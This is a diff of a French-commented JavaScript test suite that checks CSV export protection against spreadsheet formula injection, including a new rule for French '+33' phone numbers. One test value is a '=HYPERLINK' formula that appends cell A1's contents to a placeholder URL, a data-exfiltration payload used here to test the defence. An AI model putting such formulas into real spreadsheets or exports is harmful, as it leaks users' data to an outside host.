@@ -24,9 +24,12 @@ const lireBlob = (E, b) => new Promise((res, rej) => { const r = new E.w.FileRea
   verifier(C('Dupont') === '"Dupont"' && C('a"b') === '"a""b"' && C(null) === '""' && J('celluleCSV(12)') === '"12"', 'texte ordinaire, guillemets, vide et nombre : comme avant');
   verifier(J('texteCSV(["A", "B"], [["=1+1", "-12,50"]])') === '﻿"A";"B"\r\n"\'=1+1";"-12,50"', 'texteCSV : marque d’ordre, point-virgule, fins de ligne Windows');
   // telechargerCSV (une vingtaine d'exports) et exporterCSV (tableaux de travail) produisent le même fichier
-  let n = A.fichiers.length; I('telechargerCSV("Essai", ["Nom", "Montant"], [["=1+1", "-12,50"], ["+33 6 00 00 00 00", -3]])'); await sleep(100);
+  // alpha 0.73.11 (P129) : dans le fichier, un numéro français « +33 … » est d'abord écrit « 0… » (sans « + », donc sans apostrophe) ; un numéro
+  // étranger garde son « + » et l'apostrophe. La cellule seule (celluleCSV, ci-dessus) neutralise toujours « +33 6… » : la protection n'est pas assouplie.
+  let n = A.fichiers.length; I('telechargerCSV("Essai", ["Nom", "Montant"], [["=1+1", "-12,50"], ["+33 6 00 00 00 00", -3], ["+44 20 7946 0958", -3]])'); await sleep(100);
   const f1 = A.fichiers.slice(n).find(f => f.type === 'csv'), t1 = f1 ? await lireBlob(A, f1.blob) : '';
-  verifier(f1 && f1.nom === 'Essai.csv' && t1 === '﻿"Nom";"Montant"\r\n"\'=1+1";"-12,50"\r\n"\'+33 6 00 00 00 00";"-3"', 'telechargerCSV : cellules neutralisées dans le fichier', JSON.stringify(t1));
+  verifier(f1 && f1.nom === 'Essai.csv' && t1 === '﻿"Nom";"Montant"\r\n"\'=1+1";"-12,50"\r\n"06 00 00 00 00";"-3"\r\n"\'+44 20 7946 0958";"-3"',
+    'telechargerCSV : cellules neutralisées dans le fichier ; numéro français écrit « 06 … » sans apostrophe, numéro étranger « +44 … » neutralisé (P129)', JSON.stringify(t1));
   const dossier = J('S.eleves.find(e => estInscrit(e))[COL.dossier]');
   I(`window.__T = { id: 99999, nom: 'Essai: tableau', cible: 'eleves', eleves: [${JSON.stringify(dossier)}], classes: [], regimes: [], sources: [], colonnes: [{ id: 'c1', nom: '=1+1', type: 'texte' }, { id: 'c2', nom: 'Montant', type: 'texte' }] };
     S.valeurs.set(cleValeurTableau(99999, ${JSON.stringify(dossier)}, 'c1'), { valeur: '=HYPERLINK("https://exemple.invalid/?"&A1,"clic")' }); S.valeurs.set(cleValeurTableau(99999, ${JSON.stringify(dossier)}, 'c2'), { valeur: '-12,50' });`);
